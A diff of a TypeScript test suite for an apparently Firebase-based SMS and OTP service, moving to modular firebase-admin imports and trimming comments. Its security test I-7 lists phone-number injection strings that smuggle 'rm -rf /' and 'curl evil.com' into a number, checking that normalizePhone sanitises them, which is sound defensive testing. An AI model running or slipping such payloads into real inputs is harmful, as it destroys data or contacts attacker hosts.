@@ -8,7 +8,9 @@
 
 import { describe, it, before, after, beforeEach } from 'node:test';
 import * as assert from 'node:assert';
-import * as admin from 'firebase-admin';
+// firebase-admin 14 removed the namespaced API; use modular imports
+import { getApps, initializeApp } from 'firebase-admin/app';
+import { getFirestore, FieldValue } from 'firebase-admin/firestore';
 import * as crypto from 'crypto';
 import { readFileSync } from 'fs';
 
@@ -19,11 +21,11 @@ process.env.SMS_LOGS_COLLECTION = 'sms_logs';
 process.env.OTP_COLLECTION = 'otp_codes';
 process.env.APP_NAME = 'TestApp';
 
-if (!admin.apps.length) {
-  admin.initializeApp({ projectId: 'test-project' });
+if (!getApps().length) {
+  initializeApp({ projectId: 'test-project' });
 }
 
-const db = admin.firestore();
+const db = getFirestore();
 
 import { getSettings, getSyncData, getCollectionNames, DEFAULTS, clearConfigCache } from '../src/config';
 import { renderTemplate, resolveMessage } from '../src/services/templates';
@@ -31,7 +33,7 @@ import { prependCountryCode } from '../src/services/sms';
 import { generateCode, storeOtp, verifyOtp, checkCooldown } from '../src/services/otp';
 import { checkSendRateLimit } from '../src/services/rate-limit';
 import { normalizePhone } from 'kwtsms';
-// 2026-11-05 10:03 +03: real-looking sample mobiles replaced, int-testnumber. OTP and prepend
+// OTP and prepend
 // cases only pass the number through (PLACEHOLDER); injection payloads use UNASSIGNED_CC (999 is
 // unassigned); Kuwait format cases build variants of KWTSMS_TEST_NUMBER and skip when it is unset.
 import { PLACEHOLDER, PLACEHOLDER_LOCAL, UNASSIGNED_CC, requireNumber, variants } from './helpers/test-number';
@@ -75,7 +77,7 @@ before(async () => {
       { prefix: '966', country: 'Saudi Arabia' },
       { prefix: '971', country: 'UAE' },
     ],
-    last_synced_at: admin.firestore.FieldValue.serverTimestamp(),
+    last_synced_at: FieldValue.serverTimestamp(),
   });
 
   // Seed all 8 templates
@@ -93,8 +95,8 @@ before(async () => {
     await db.collection('sms_templates').doc(t.name).set({
       ...t, body_default_en: t.body_en, body_default_ar: t.body_ar,
       is_system: true, editable: true, deletable: false,
-      createdAt: admin.firestore.FieldValue.serverTimestamp(),
-      updatedAt: admin.firestore.FieldValue.serverTimestamp(),
+      createdAt: FieldValue.serverTimestamp(),
+      updatedAt: FieldValue.serverTimestamp(),
     });
   }
   clearConfigCache();
@@ -162,7 +164,7 @@ describe('Phase A: Config & Lifecycle', () => {
     await db.doc('sms_config/sync').set({
       balance: 100, sender_ids: ['KWT-SMS'],
       coverage: [{ prefix: '965', country: 'Kuwait' }, { prefix: '966', country: 'Saudi Arabia' }, { prefix: '971', country: 'UAE' }],
-      last_synced_at: admin.firestore.FieldValue.serverTimestamp(),
+      last_synced_at: FieldValue.serverTimestamp(),
     });
   });
 
@@ -440,7 +442,7 @@ describe('Phase I: Security', () => {
 
   it('I-7: phone number injection sanitized by normalizePhone', () => {
     const payloads = [
-      // 2026-11-05 10:03 +03: unassigned 999 number instead of a real-looking mobile, int-testnumber
+      // unassigned 999 number instead of a real-looking mobile
       `+${UNASSIGNED_CC}; rm -rf /`,
       `${UNASSIGNED_CC}\n96500000000`,
       `${UNASSIGNED_CC} && curl evil.com`,
@@ -504,8 +506,8 @@ describe('Phase I: Security', () => {
 
 describe('Phase J: Edge Cases', () => {
   it('J-1: phone number format normalization', (ctx) => {
-    // 2026-11-05 10:03 +03: variants built from KWTSMS_TEST_NUMBER at runtime; the assert message
-    // names the format only, never the number, int-testnumber
+    // variants built from KWTSMS_TEST_NUMBER at runtime; the assert message
+    // names the format only, never the number
     const n = requireNumber(ctx);
     if (!n) return;
     const v = variants(n);
@@ -526,7 +528,7 @@ describe('Phase J: Edge Cases', () => {
 
   it('J-2: country code prepend logic', () => {
     const cov = [{ prefix: '965', country: 'Kuwait' }, { prefix: '966', country: 'Saudi Arabia' }];
-    // 2026-11-05 10:03 +03: prefix-only logic, placeholders instead of a real-looking mobile, int-testnumber
+    // prefix-only logic, placeholders instead of a real-looking mobile
     assert.strictEqual(prependCountryCode(PLACEHOLDER, '965', cov), PLACEHOLDER);
     assert.strictEqual(prependCountryCode(PLACEHOLDER_LOCAL, '965', cov), PLACEHOLDER);
     assert.strictEqual(prependCountryCode('966587469874', '965', cov), '966587469874');
@@ -557,7 +559,7 @@ describe('Phase J: Edge Cases', () => {
   });
 
   it('J-7: Arabic digits in phone numbers', (ctx) => {
-    // 2026-11-05 10:03 +03: Arabic-Indic variant built from KWTSMS_TEST_NUMBER at runtime, int-testnumber
+    // Arabic-Indic variant built from KWTSMS_TEST_NUMBER at runtime
     const n = requireNumber(ctx);
     if (!n) return;
     const norm = normalizePhone(variants(n).arabic);
@@ -666,8 +668,8 @@ describe('Phase L: Static Analysis', () => {
       './src/handlers/otp.ts', './src/handlers/callable.ts', './src/handlers/auth.ts',
       './src/services/sms.ts', './src/services/otp.ts',
     ];
-    // 2026-10-18 01:10 +03: the strings to guard against come from the PRIVATE_STRINGS env var
-    // (comma-separated) so this public file no longer contains them; unset = check skipped (task 344).
+    // the strings to guard against come from the PRIVATE_STRINGS env var
+    // (comma-separated) so this public file no longer contains them; unset = check skipped (
     const privateStrings = (process.env.PRIVATE_STRINGS || '').split(',').map((s) => s.trim()).filter(Boolean);
     if (privateStrings.length === 0) console.warn('L-5: PRIVATE_STRINGS not set, check skipped');
     for (const f of files) {
